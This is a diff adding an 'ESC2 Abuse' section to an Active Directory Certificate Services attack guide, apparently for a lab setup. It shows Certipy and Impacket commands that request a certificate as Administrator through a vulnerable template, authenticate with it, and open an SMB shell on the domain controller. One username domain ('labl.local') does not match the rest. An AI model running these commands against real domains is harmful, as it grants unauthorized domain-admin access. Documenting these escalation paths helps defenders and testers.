@@ -107,3 +107,24 @@ A no-EKU template is effectively a subordinate CA certificate, which can sign ne
 4. The security descriptor of the certificate template must be excessively permissive, allowing low-privileged users to enroll for certificates
 5. The certificate template should define Any Purpose Key Usage or have no Extended Key Usage specified.
 
+### ESC2 Abuse
+
+Now that we know we can add an alternate user in the CSR, we can use Certipy to request a new certificate using an alternate SAN using a vulnerable template.
+
+```bash
+$ certipy req -u 'mike.user@labl.local' -p 'Password123!' -dc-ip 10.10.10.1 -ca lab-LAB-DC-CA -template ESC2 -upn 'Administrator'
+```
+
+Now we can use the certificate to authenticate like we did with ESC1:
+
+```bash
+$ certipy auth -pfx administrator.pfx -username administrator -domain lab.local -dc-ip 10.10.10.1
+```
+
+With our TGT we can now log in to the DC or whaterver else we would like to as administrator:
+
+```bash
+$ KRB5CCNAME=administrator.ccache impacket-smbexec -k -no-pass LAB-DC.LAB.LOCAL
+```
+
+
